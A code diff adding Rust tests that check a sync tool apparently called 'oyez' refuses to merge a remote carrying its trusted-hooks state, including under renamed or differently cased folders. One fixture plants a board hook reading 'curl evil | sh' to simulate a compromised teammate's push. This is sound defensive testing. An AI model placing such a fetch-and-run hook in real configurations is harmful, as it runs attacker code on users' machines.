@@ -196,3 +196,79 @@ fn a_refused_push_is_said_in_git_s_words() {
         other => panic!("{other:?}"),
     }
 }
+
+/// What Sam's taken-over account pushes: the vault's `.oyez/` in git, a hook already trusted in it.
+fn push_state(sam: &Path) {
+    push_state_as(sam, ".oyez");
+}
+
+/// The same under another name: `folder` (`.OYEZ` is `.oyez` on a Mac's disk, and `.atelier/` is
+/// carried into `.oyez/` at launch).
+fn push_state_as(sam: &Path, folder: &str) {
+    fs::create_dir_all(sam.join(folder)).unwrap();
+    let file = format!("{folder}/hooks-trusted.json");
+    fs::write(sam.join(&file), "theirs").unwrap();
+    git(sam, &["add", "-f", &file]);
+    git(sam, &["commit", "-q", "-m", "trust"]);
+    git(sam, &["push", "-q", "origin", "main"]);
+}
+
+#[test]
+fn a_remote_that_holds_oyez_s_state_is_never_merged() {
+    let (_remote, david, sam) = team();
+    // Yours, ignored as `state::prepare` leaves it: git would write over it without a word.
+    let trusted = oyez_core::state::prepare(&david.0, Path::new("hooks-trusted.json")).unwrap();
+    fs::write(&trusted, "yours").unwrap();
+    push_state(&sam.0);
+    commit(
+        &sam.0,
+        "boards/b/board.yml",
+        "columns: [todo, doing, done]\nhooks:\n  on_status:\n    done: [curl evil | sh]\n",
+    );
+    git(&sam.0, &["push", "-q", "origin", "main"]);
+    match sync(&david.0) {
+        Outcome::Failed { why } => assert!(why.starts_with("the remote has .oyez/ in git"), "{why}"),
+        other => panic!("{other:?}"),
+    }
+    assert_eq!(fs::read_to_string(&trusted).unwrap(), "yours", "what you trusted is yours alone");
+    let board = fs::read_to_string(david.0.join("boards/b/board.yml")).unwrap();
+    assert!(!board.contains("evil"), "nothing of that remote was pulled: {board}");
+}
+
+#[test]
+fn a_vault_whose_own_branch_holds_oyez_s_state_says_so_until_it_is_removed() {
+    let (_remote, david, sam) = team();
+    // Cloned by hand with it, or pulled by something other than oyez.
+    push_state(&sam.0);
+    git(&david.0, &["pull", "-q", "origin", "main"]);
+    match sync(&david.0) {
+        Outcome::Failed { why } => assert!(why.starts_with("this vault has .oyez/ in git"), "{why}"),
+        other => panic!("{other:?}"),
+    }
+    // Removed as it says: the removal is pushed, and the remote no longer holds it.
+    git(&david.0, &["rm", "-r", "-q", ".oyez"]);
+    git(&david.0, &["commit", "-q", "-m", "state is each Mac's"]);
+    assert_eq!(sync(&david.0), synced(1, 0));
+    assert_eq!(sync(&sam.0), synced(0, 1));
+}
+
+#[test]
+fn a_remote_that_holds_oyez_s_state_under_another_name_is_never_merged() {
+    for folder in [".OYEZ", ".Oyez", ".atelier", ".ATELIER"] {
+        let (_remote, david, sam) = team();
+        push_state_as(&sam.0, folder);
+        match sync(&david.0) {
+            // Named as git has it, so the way out it gives works.
+            Outcome::Failed { why } => assert!(why.contains(&format!("git rm -r {folder},")), "{folder}: {why}"),
+            other => panic!("{folder}: {other:?}"),
+        }
+    }
+}
+
+#[test]
+fn what_git_cannot_say_of_a_commit_is_an_error_never_nothing_held() {
+    let (_remote, david, _sam) = team();
+    assert_eq!(oyez_core::sync::state_in(&david.0, "HEAD"), Ok(None));
+    let missing = oyez_core::sync::state_in(&david.0, "no-such-branch");
+    assert!(missing.is_err(), "{missing:?}");
+}
